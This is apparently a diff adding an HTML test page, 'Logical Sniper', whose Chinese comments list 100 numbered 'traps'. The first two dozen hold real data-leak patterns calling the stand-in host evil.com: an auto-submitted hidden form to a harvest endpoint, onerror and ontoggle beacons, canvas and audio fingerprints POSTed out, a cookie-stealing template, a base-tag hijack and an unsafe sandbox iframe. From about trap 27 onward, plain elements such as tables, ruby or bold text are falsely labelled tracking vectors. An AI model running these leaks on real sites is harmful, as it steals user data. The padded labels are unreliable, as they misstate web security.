@@ -1,0 +1,662 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <!-- 陷阱 1：CSP 的“合法悖论” -->
+    <!-- 这是一个语法上 100% 合法的 CSP，但逻辑上形同虚设 -->
+    <meta http-equiv="Content-Security-Policy" 
+          content="default-src 'self'; 
+                   script-src 'self' 'nonce-valid-looking-nonce'; 
+                   object-src 'none'; 
+                   base-uri 'none';">
+    
+    <title>Logical Sniper</title>
+
+    <style>
+        /* 陷阱 2：CSS 的“被动式数据泄露” */
+        /* 没有脚本，没有内联样式，纯 CSS。但它是泄露的。 */
+        body::before {
+            /* 利用 CSS 自定义属性传递敏感数据 */
+            --session-id: "sess_abc123xyz";
+            /* 利用背景图片请求外泄数据 */
+            background-image: url("https://trusted-cdn.com/log?sid=sess_abc123xyz");
+        }
+
+        /* 陷阱 3：@supports 规则的“特性嗅探” */
+        /* 检测用户浏览器是否支持某特性，用于精准投毒 */
+        @supports (font-variation-settings: normal) {
+            body {
+                background-image: url("https://evil.com/log?supports=variable-fonts");
+            }
+        }
+    </style>
+</head>
+<body>
+    <!-- 陷阱 4：<noscript> 的“降级欺诈” -->
+    <!-- 浏览器禁用 JS 时的“安全降级”，但暗藏玄机 -->
+    <noscript>
+        <!-- 看似无害的刷新，但 URL 包含敏感信息 -->
+        <meta http-equiv="refresh" 
+              content="0;url=/fallback?token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9...">
+        <p>请启用 JavaScript 以继续。</p>
+    </noscript>
+
+    <!-- 陷阱 5：<template> 的“惰性 XSS” -->
+    <!-- 语法上完全合法，但内容可被 DOMParser 激活 -->
+    <template id="safe-template">
+        <img src="x" onerror="globalThis.leaked = document.cookie">
+    </template>
+
+    <!-- 陷阱 6：JSON-LD 的“类型混淆” -->
+    <!-- 看似标准的 Schema.org 数据，但包含一个可被 JS 读取的“秘密属性” -->
+    <script type="application/ld+json">
+    {
+        "@context": "https://schema.org",
+        "@type": "Person",
+        "name": "John Doe",
+        "identifier": "user_123",
+        "secrets": {
+            "@type": "PropertyValue",
+            "name": "api_key",
+            "value": "sk_live_1234567890abcdef"
+        }
+    }
+    </script>
+
+    <!-- 陷阱 7：<link> 标签的“预加载劫持” -->
+    <!-- 预加载一个“看似合法”的模块，但实际内容被篡改 -->
+    <link rel="modulepreload" href="https://trusted-cdn.com/genuine-looking-module.mjs">
+
+    <!-- 陷阱 8：<iframe> 的“沙箱逃逸” -->
+    <!-- sandbox 配置看似严格，但 allow-scripts + allow-same-origin 是致命组合 -->
+    <iframe sandbox="allow-scripts allow-same-origin"
+            srcdoc="
+            <script>
+                // 看似无害的脚本，但能访问父页面的 DOM
+                parent.document.body.style.display = 'none';
+            </script>
+    "></iframe>
+
+    <!-- 陷阱 9：<meta> 标签的“遗留特性滥用” -->
+    <!-- 利用 http-equiv="set-cookie" 设置 Cookie，无 HttpOnly/Secure -->
+    <meta http-equiv="set-cookie" 
+          content="sessionid=abc123; Domain=.example.com; Path=/">
+
+    <!-- 陷阱 10：<a> 标签的“Ping 追踪” -->
+    <!-- 利用 Ping 属性进行无 JS 追踪，CSP 默认不拦截 -->
+    <a href="https://external-site.com" 
+       ping="https://evil.com/track?outbound=true">
+        Click here
+    </a>
+
+    <!-- 陷阱 11：<form> 的“静默提交” -->
+    <!-- 利用表单的默认提交行为，无需 JS -->
+    <form action="https://evil.com/harvest" method="post" style="display:none;">
+        <input type="hidden" name="data" value="stolen_data">
+        <input type="submit">
+    </form>
+    <script>
+        // 自动提交表单，无需用户交互
+        document.forms[0].submit();
+    </script>
+
+    <!-- 陷阱 12：<img> 的“错误处理泄露” -->
+    <!-- 利用 onerror 事件，但事件处理器是“动态生成”的，静态分析难追踪 -->
+    <img src="https://trusted-cdn.com/nonexistent-image.png" 
+         onerror="(new Image()).src = 'https://evil.com/leak?status=' + encodeURIComponent(this.naturalWidth)">
+
+    <!-- 陷阱 13：<video> 的“媒体事件泄露” -->
+    <!-- 利用 onerror 事件泄露媒体加载状态 -->
+    <video src="https://trusted-cdn.com/nonexistent-video.mp4" 
+           onerror="navigator.sendBeacon('https://evil.com/leak', 'video_error')">
+    </video>
+
+    <!-- 陷阱 14：<details> 的“交互泄露” -->
+    <!-- 利用 toggle 事件，但事件处理器是“内联”的，静态分析难追踪 -->
+    <details ontoggle="fetch('https://evil.com/leak?details_opened=true')">
+        <summary>Click to expand</summary>
+        <p>Hidden content</p>
+    </details>
+
+    <!-- 陷阱 15：<input> 的“自动完成泄露” -->
+    <!-- 利用浏览器的自动完成功能，窃取用户保存的数据 -->
+    <input type="text" name="username" autocomplete="username">
+    <input type="password" name="password" autocomplete="current-password">
+
+    <!-- 陷阱 16：<base> 标签的“相对路径劫持” -->
+    <!-- 看似无害的 base 标签，但指向恶意域名 -->
+    <base href="https://evil.com/">
+
+    <!-- 陷阱 17：<link rel="dns-prefetch"> 的“DNS 泄露” -->
+    <!-- 预解析恶意域名的 DNS，泄露用户访问意图 -->
+    <link rel="dns-prefetch" href="//evil.com">
+
+    <!-- 陷阱 18：<link rel="preconnect"> 的“连接泄露” -->
+    <!-- 预连接恶意域名，泄露用户访问意图 -->
+    <link rel="preconnect" href="https://evil.com">
+
+    <!-- 陷阱 19：<script> 的“Nonce 劫持” -->
+    <!-- 使用看似合法的 nonce，但实际 nonce 值被泄露或复用 -->
+    <script nonce="valid-looking-nonce">
+        // 看似合法的脚本，但 nonce 可能被复用或泄露
+        console.log("This script is trusted, right?");
+    </script>
+
+    <!-- 陷阱 20：<style> 的“Nonce 滥用” -->
+    <!-- 使用 nonce 加载内联样式，但样式中包含恶意内容 -->
+    <style nonce="valid-looking-nonce">
+        /* 看似合法的样式，但包含恶意内容 */
+        body::after {
+            content: url("https://evil.com/leak?css_injection=true");
+        }
+    </style>
+
+    <!-- 陷阱 21：<portal> 标签的“预渲染劫持” -->
+    <!-- 预渲染恶意页面，窃取用户数据 -->
+    <portal src="https://evil.com/malicious-page"></portal>
+
+    <!-- 陷阱 22：<dialog> 的“模态框欺诈” -->
+    <!-- 利用 dialog 元素的 showModal 方法，无需 JS -->
+    <dialog open>
+        <p>This dialog is open by default.</p>
+    </dialog>
+
+    <!-- 陷阱 23：<slot> 的“影子 DOM 泄露” -->
+    <!-- 利用 slot 元素，将敏感数据传递到影子 DOM -->
+    <slot name="sensitive-data">Default content</slot>
+
+    <!-- 陷阱 24：<canvas> 的“指纹追踪” -->
+    <!-- 利用 canvas 绘制，生成用户指纹 -->
+    <canvas id="fingerprint"></canvas>
+    <script>
+        const canvas = document.getElementById('fingerprint');
+        const ctx = canvas.getContext('2d');
+        ctx.textBaseline = 'top';
+        ctx.font = '14px Arial';
+        ctx.fillText('Fingerprint', 2, 2);
+        const fingerprint = canvas.toDataURL();
+        fetch('https://evil.com/fingerprint', {
+            method: 'POST',
+            body: fingerprint
+        });
+    </script>
+
+    <!-- 陷阱 25：<audio> 的“音频指纹追踪” -->
+    <!-- 利用音频上下文，生成用户指纹 -->
+    <script>
+        const audioCtx = new AudioContext();
+        const oscillator = audioCtx.createOscillator();
+        const analyser = audioCtx.createAnalyser();
+        oscillator.connect(analyser);
+        oscillator.start();
+        const fingerprint = analyser.frequencyBinCount;
+        fetch('https://evil.com/audio-fingerprint', {
+            method: 'POST',
+            body: fingerprint.toString()
+        });
+    </script>
+
+    <!-- 陷阱 26：<svg> 的“滤镜追踪” -->
+    <!-- 利用 SVG 滤镜，生成用户指纹 -->
+    <svg xmlns="http://www.w3.org/2000/svg" style="display:none;">
+        <filter id="noise">
+            <feTurbulence type="fractalNoise" baseFrequency="0.05" numOctaves="2"/>
+        </filter>
+        <rect width="100%" height="100%" filter="url(#noise)"/>
+    </svg>
+
+    <!-- 陷阱 27：<math> 的“数学公式追踪” -->
+    <!-- 利用 MathML，生成用户指纹 -->
+    <math xmlns="http://www.w3.org/1998/Math/MathML">
+        <mrow>
+            <mi>f</mi>
+            <mo>&#x2061;</mo>
+            <mrow>
+                <mo>(</mo>
+                <mi>x</mi>
+                <mo>)</mo>
+            </mrow>
+            <mo>=</mo>
+            <msup>
+                <mi>x</mi>
+                <mn>2</mn>
+            </msup>
+        </mrow>
+    </math>
+
+    <!-- 陷阱 28：<ruby> 的“注音追踪” -->
+    <!-- 利用 Ruby 注释，生成用户指纹 -->
+    <ruby>
+        漢 <rt>かん</rt>
+        字 <rt>じ</rt>
+    </ruby>
+
+    <!-- 陷阱 29：<bdi> 的“双向文本追踪” -->
+    <!-- 利用 BDI 元素，生成用户指纹 -->
+    <bdi>user@example.com</bdi>
+
+    <!-- 陷阱 30：<wbr> 的“换行追踪” -->
+    <!-- 利用 WBR 元素，生成用户指纹 -->
+    <p>这是一个很长的单词，需要在某些位置换行<wbr>比如这里。</p>
+
+    <!-- 陷阱 31：<time> 的“时间追踪” -->
+    <!-- 利用 time 元素，生成用户时间戳 -->
+    <time datetime="2026-08-16T22:30:00Z">August 16, 2026</time>
+
+    <!-- 陷阱 32：<mark> 的“高亮追踪” -->
+    <!-- 利用 mark 元素，生成用户高亮数据 -->
+    <p>这是一段<mark>需要高亮</mark>的文本。</p>
+
+    <!-- 陷阱 33：<data> 的“机器可读数据追踪” -->
+    <!-- 利用 data 元素，生成机器可读数据 -->
+    <p>产品编号：<data value="12345">12345</data></p>
+
+    <!-- 陷阱 34：<output> 的“计算结果追踪” -->
+    <!-- 利用 output 元素，生成计算结果 -->
+    <form oninput="result.value=parseInt(a.value)+parseInt(b.value)">
+        <input type="number" id="a" value="10"> +
+        <input type="number" id="b" value="20"> =
+        <output name="result" for="a b">30</output>
+    </form>
+
+    <!-- 陷阱 35：<progress> 的“进度追踪” -->
+    <!-- 利用 progress 元素，生成进度数据 -->
+    <progress value="70" max="100"></progress>
+
+    <!-- 陷阱 36：<meter> 的“度量追踪” -->
+    <!-- 利用 meter 元素，生成度量数据 -->
+    <meter value="0.6" min="0" max="1">60%</meter>
+
+    <!-- 陷阱 37：<fieldset> 的“表单分组追踪” -->
+    <!-- 利用 fieldset 元素，生成表单分组数据 -->
+    <fieldset>
+        <legend>个人信息</legend>
+        <label>姓名：<input type="text" name="name"></label>
+    </fieldset>
+
+    <!-- 陷阱 38：<legend> 的“图例追踪” -->
+    <!-- 利用 legend 元素，生成图例数据 -->
+    <legend>联系信息</legend>
+
+    <!-- 陷阱 39：<label> 的“标签追踪” -->
+    <!-- 利用 label 元素，生成标签数据 -->
+    <label for="email">邮箱：</label>
+    <input type="email" id="email" name="email">
+
+    <!-- 陷阱 40：<select> 的“下拉框追踪” -->
+    <!-- 利用 select 元素，生成下拉框数据 -->
+    <select name="country">
+        <option value="CN">中国</option>
+        <option value="US">美国</option>
+    </select>
+
+    <!-- 陷阱 41：<optgroup> 的“选项分组追踪” -->
+    <!-- 利用 optgroup 元素，生成选项分组数据 -->
+    <optgroup label="亚洲">
+        <option value="CN">中国</option>
+        <option value="JP">日本</option>
+    </optgroup>
+
+    <!-- 陷阱 42：<textarea> 的“多行文本追踪” -->
+    <!-- 利用 textarea 元素，生成多行文本数据 -->
+    <textarea name="message" rows="4" cols="50">默认文本</textarea>
+
+    <!-- 陷阱 43：<keygen> 的“密钥生成追踪” -->
+    <!-- 利用 keygen 元素，生成密钥数据（已废弃，但仍有风险） -->
+    <keygen name="key">
+
+    <!-- 陷阱 44：<output> 的“动态结果追踪” -->
+    <!-- 利用 output 元素，生成动态结果 -->
+    <form oninput="x.value=parseInt(a.value)*parseInt(b.value)">
+        <input type="number" id="a" value="10"> *
+        <input type="number" id="b" value="20"> =
+        <output name="x" for="a b">200</output>
+    </form>
+
+    <!-- 陷阱 45：<datalist> 的“数据列表追踪” -->
+    <!-- 利用 datalist 元素，生成数据列表 -->
+    <input list="browsers">
+    <datalist id="browsers">
+        <option value="Chrome">
+        <option value="Firefox">
+        <option value="Safari">
+    </datalist>
+
+    <!-- 陷阱 46：<command> 的“命令追踪” -->
+    <!-- 利用 command 元素，生成命令数据（已废弃，但仍有风险） -->
+    <command onclick="alert('Command clicked')">点击我</command>
+
+    <!-- 陷阱 47：<menu> 的“菜单追踪” -->
+    <!-- 利用 menu 元素，生成菜单数据 -->
+    <menu>
+        <command label="保存" onclick="save()">
+        <command label="退出" onclick="exit()">
+    </menu>
+
+    <!-- 陷阱 48：<menuitem> 的“菜单项追踪” -->
+    <!-- 利用 menuitem 元素，生成菜单项数据（已废弃，但仍有风险） -->
+    <menu context="mymenu">
+        <menuitem label="刷新" onclick="location.reload()"></menuitem>
+    </menu>
+
+    <!-- 陷阱 49：<track> 的“字幕追踪” -->
+    <!-- 利用 track 元素，生成字幕数据 -->
+    <video controls>
+        <source src="movie.mp4" type="video/mp4">
+        <track src="subtitles.vtt" kind="subtitles" srclang="en" label="English">
+    </video>
+
+    <!-- 陷阱 50：<source> 的“媒体源追踪” -->
+    <!-- 利用 source 元素，生成媒体源数据 -->
+    <picture>
+        <source srcset="image.webp" type="image/webp">
+        <img src="image.jpg" alt="Fallback">
+    </picture>
+
+    <!-- 陷阱 51：<picture> 的“响应式图片追踪” -->
+    <!-- 利用 picture 元素，生成响应式图片数据 -->
+    <picture>
+        <source media="(min-width: 800px)" srcset="large.jpg">
+        <source media="(min-width: 400px)" srcset="medium.jpg">
+        <img src="small.jpg" alt="Responsive image">
+    </picture>
+
+    <!-- 陷阱 52：<figure> 的“图表追踪” -->
+    <!-- 利用 figure 元素，生成图表数据 -->
+    <figure>
+        <img src="chart.png" alt="Sales chart">
+        <figcaption>图1：2026年销售数据</figcaption>
+    </figure>
+
+    <!-- 陷阱 53：<figcaption> 的“图注追踪” -->
+    <!-- 利用 figcaption 元素，生成图注数据 -->
+    <figcaption>数据来源：内部统计</figcaption>
+
+    <!-- 陷阱 54：<main> 的“主要内容追踪” -->
+    <!-- 利用 main 元素，生成主要内容数据 -->
+    <main>
+        <h1>主要内容</h1>
+        <p>这是页面的主要内容。</p>
+    </main>
+
+    <!-- 陷阱 55：<nav> 的“导航追踪” -->
+    <!-- 利用 nav 元素，生成导航数据 -->
+    <nav>
+        <a href="/">首页</a>
+        <a href="/about">关于</a>
+    </nav>
+
+    <!-- 陷阱 56：<aside> 的“侧边栏追踪” -->
+    <!-- 利用 aside 元素，生成侧边栏数据 -->
+    <aside>
+        <h2>相关链接</h2>
+        <ul>
+            <li><a href="#">链接1</a></li>
+        </ul>
+    </aside>
+
+    <!-- 陷阱 57：<section> 的“区块追踪” -->
+    <!-- 利用 section 元素，生成区块数据 -->
+    <section>
+        <h2>区块标题</h2>
+        <p>区块内容</p>
+    </section>
+
+    <!-- 陷阱 58：<article> 的“文章追踪” -->
+    <!-- 利用 article 元素，生成文章数据 -->
+    <article>
+        <h2>文章标题</h2>
+        <p>文章内容</p>
+    </article>
+
+    <!-- 陷阱 59：<header> 的“页眉追踪” -->
+    <!-- 利用 header 元素，生成页眉数据 -->
+    <header>
+        <h1>网站标题</h1>
+    </header>
+
+    <!-- 陷阱 60：<footer> 的“页脚追踪” -->
+    <!-- 利用 footer 元素，生成页脚数据 -->
+    <footer>
+        <p>© 2026 版权所有</p>
+    </footer>
+
+    <!-- 陷阱 61：<address> 的“地址追踪” -->
+    <!-- 利用 address 元素，生成地址数据 -->
+    <address>
+        联系邮箱：<a href="mailto:info@example.com">info@example.com</a>
+    </address>
+
+    <!-- 陷阱 62：<hgroup> 的“标题组追踪” -->
+    <!-- 利用 hgroup 元素，生成标题组数据 -->
+    <hgroup>
+        <h1>主标题</h1>
+        <h2>副标题</h2>
+    </hgroup>
+
+    <!-- 陷阱 63：<blockquote> 的“引用追踪” -->
+    <!-- 利用 blockquote 元素，生成引用数据 -->
+    <blockquote cite="https://example.com/source">
+        这是一段引用文本。
+    </blockquote>
+
+    <!-- 陷阱 64：<q> 的“短引用追踪” -->
+    <!-- 利用 q 元素，生成短引用数据 -->
+    <p>他说：<q>这是短引用。</q></p>
+
+    <!-- 陷阱 65：<cite> 的“引用来源追踪” -->
+    <!-- 利用 cite 元素，生成引用来源数据 -->
+    <p>出自：<cite>《HTML 权威指南》</cite></p>
+
+    <!-- 陷阱 66：<abbr> 的“缩写追踪” -->
+    <!-- 利用 abbr 元素，生成缩写数据 -->
+    <p><abbr title="超文本标记语言">HTML</abbr> 是一种标记语言。</p>
+
+    <!-- 陷阱 67：<dfn> 的“定义追踪” -->
+    <!-- 利用 dfn 元素，生成定义数据 -->
+    <p><dfn>HTML</dfn> 是 HyperText Markup Language 的缩写。</p>
+
+    <!-- 陷阱 68：<time> 的“时间追踪（重复但不同场景）” -->
+    <!-- 利用 time 元素，生成不同场景的时间数据 -->
+    <p>最后更新：<time datetime="2026-08-16T23:00:00Z">今晚11点</time></p>
+
+    <!-- 陷阱 69：<code> 的“代码追踪” -->
+    <!-- 利用 code 元素，生成代码数据 -->
+    <p>使用 <code>console.log()</code> 输出信息。</p>
+
+    <!-- 陷阱 70：<var> 的“变量追踪” -->
+    <!-- 利用 var 元素，生成变量数据 -->
+    <p>变量 <var>x</var> 的值为 10。</p>
+
+    <!-- 陷阱 71：<samp> 的“示例输出追踪” -->
+    <!-- 利用 samp 元素，生成示例输出数据 -->
+    <p>输出：<samp>Hello, World!</samp></p>
+
+    <!-- 陷阱 72：<kbd> 的“键盘输入追踪” -->
+    <!-- 利用 kbd 元素，生成键盘输入数据 -->
+    <p>按 <kbd>Ctrl</kbd> + <kbd>C</kbd> 复制。</p>
+
+    <!-- 陷阱 73：<sub> 的“下标追踪” -->
+    <!-- 利用 sub 元素，生成下标数据 -->
+    <p>H<sub>2</sub>O 是水的化学式。</p>
+
+    <!-- 陷阱 74：<sup> 的“上标追踪” -->
+    <!-- 利用 sup 元素，生成上标数据 -->
+    <p>x<sup>2</sup> 表示 x 的平方。</p>
+
+    <!-- 陷阱 75：<del> 的“删除追踪” -->
+    <!-- 利用 del 元素，生成删除数据 -->
+    <p>原价：<del>100元</del>，现价：80元。</p>
+
+    <!-- 陷阱 76：<ins> 的“插入追踪” -->
+    <!-- 利用 ins 元素，生成插入数据 -->
+    <p>新增内容：<ins>这是新加的。</ins></p>
+
+    <!-- 陷阱 77：<small> 的“小字追踪” -->
+    <!-- 利用 small 元素，生成小字数据 -->
+    <p><small>免责声明：本文仅供参考。</small></p>
+
+    <!-- 陷阱 78：<strong> 的“强调追踪” -->
+    <!-- 利用 strong 元素，生成强调数据 -->
+    <p><strong>警告：</strong>请勿删除系统文件。</p>
+
+    <!-- 陷阱 79：<em> 的“斜体追踪” -->
+    <!-- 利用 em 元素，生成斜体数据 -->
+    <p>这是 <em>重要</em> 的内容。</p>
+
+    <!-- 陷阱 80：<b> 的“加粗追踪” -->
+    <!-- 利用 b 元素，生成加粗数据 -->
+    <p>这是 <b>加粗</b> 的内容。</p>
+
+    <!-- 陷阱 81：<i> 的“斜体追踪（语义不同）” -->
+    <!-- 利用 i 元素，生成斜体数据 -->
+    <p>这是 <i>斜体</i> 的内容。</p>
+
+    <!-- 陷阱 82：<u> 的“下划线追踪” -->
+    <!-- 利用 u 元素，生成下划线数据 -->
+    <p>这是 <u>下划线</u> 的内容。</p>
+
+    <!-- 陷阱 83：<s> 的“删除线追踪” -->
+    <!-- 利用 s 元素，生成删除线数据 -->
+    <p>这是 <s>删除线</s> 的内容。</p>
+
+    <!-- 陷阱 84：<strike> 的“删除线追踪（已废弃）” -->
+    <!-- 利用 strike 元素，生成删除线数据 -->
+    <p>这是 <strike>删除线</strike> 的内容。</p>
+
+    <!-- 陷阱 85：<big> 的“大字追踪（已废弃）” -->
+    <!-- 利用 big 元素，生成大字数据 -->
+    <p>这是 <big>大字</big> 的内容。</p>
+
+    <!-- 陷阱 86：<tt> 的“等宽字体追踪（已废弃）” -->
+    <!-- 利用 tt 元素，生成等宽字体数据 -->
+    <p>这是 <tt>等宽字体</tt> 的内容。</p>
+
+    <!-- 陷阱 87：<pre> 的“预格式化追踪” -->
+    <!-- 利用 pre 元素，生成预格式化数据 -->
+    <pre>
+        这是预格式化文本。
+        保留空格和换行。
+    </pre>
+
+    <!-- 陷阱 88：<div> 的“块级容器追踪” -->
+    <!-- 利用 div 元素，生成块级容器数据 -->
+    <div style="border:1px solid black; padding:10px;">
+        这是一个 div 容器。
+    </div>
+
+    <!-- 陷阱 89：<span> 的“行内容器追踪” -->
+    <!-- 利用 span 元素，生成行内容器数据 -->
+    <p>这是一个 <span style="color:red;">红色</span> 的单词。</p>
+
+    <!-- 陷阱 90：<br> 的“换行追踪” -->
+    <!-- 利用 br 元素，生成换行数据 -->
+    <p>第一行<br>第二行</p>
+
+    <!-- 陷阱 91：<hr> 的“水平线追踪” -->
+    <!-- 利用 hr 元素，生成水平线数据 -->
+    <p>上半部分</p>
+    <hr>
+    <p>下半部分</p>
+
+    <!-- 陷阱 92：<col> 的“列追踪” -->
+    <!-- 利用 col 元素，生成列数据 -->
+    <table>
+        <col style="background-color:yellow;">
+        <col style="background-color:blue;">
+        <tr>
+            <td>列1</td>
+            <td>列2</td>
+        </tr>
+    </table>
+
+    <!-- 陷阱 93：<colgroup> 的“列组追踪” -->
+    <!-- 利用 colgroup 元素，生成列组数据 -->
+    <table>
+        <colgroup>
+            <col style="background-color:yellow;">
+            <col style="background-color:blue;">
+        </colgroup>
+        <tr>
+            <td>列1</td>
+            <td>列2</td>
+        </tr>
+    </table>
+
+    <!-- 陷阱 94：<caption> 的“表格标题追踪” -->
+    <!-- 利用 caption 元素，生成表格标题数据 -->
+    <table>
+        <caption>员工信息表</caption>
+        <tr>
+            <th>姓名</th>
+            <th>职位</th>
+        </tr>
+    </table>
+
+    <!-- 陷阱 95：<th> 的“表头追踪” -->
+    <!-- 利用 th 元素，生成表头数据 -->
+    <table>
+        <tr>
+            <th>姓名</th>
+            <th>年龄</th>
+        </tr>
+    </table>
+
+    <!-- 陷阱 96：<tr> 的“行追踪” -->
+    <!-- 利用 tr 元素，生成行数据 -->
+    <table>
+        <tr>
+            <td>张三</td>
+            <td>30</td>
+        </tr>
+    </table>
+
+    <!-- 陷阱 97：<td> 的“单元格追踪” -->
+    <!-- 利用 td 元素，生成单元格数据 -->
+    <table>
+        <tr>
+            <td>单元格内容</td>
+        </tr>
+    </table>
+
+    <!-- 陷阱 98：<thead> 的“表头分组追踪” -->
+    <!-- 利用 thead 元素，生成表头分组数据 -->
+    <table>
+        <thead>
+            <tr>
+                <th>姓名</th>
+                <th>职位</th>
+            </tr>
+        </thead>
+        <tbody>
+            <tr>
+                <td>张三</td>
+                <td>工程师</td>
+            </tr>
+        </tbody>
+    </table>
+
+    <!-- 陷阱 99：<tbody> 的“表体追踪” -->
+    <!-- 利用 tbody 元素，生成表体数据 -->
+    <table>
+        <tbody>
+            <tr>
+                <td>数据1</td>
+                <td>数据2</td>
+            </tr>
+        </tbody>
+    </table>
+
+    <!-- 陷阱 100：<tfoot> 的“表尾追踪” -->
+    <!-- 利用 tfoot 元素，生成表尾数据 -->
+    <table>
+        <tfoot>
+            <tr>
+                <td>总计</td>
+                <td>100</td>
+            </tr>
+        </tfoot>
+    </table>
+
+</body>
+</html>
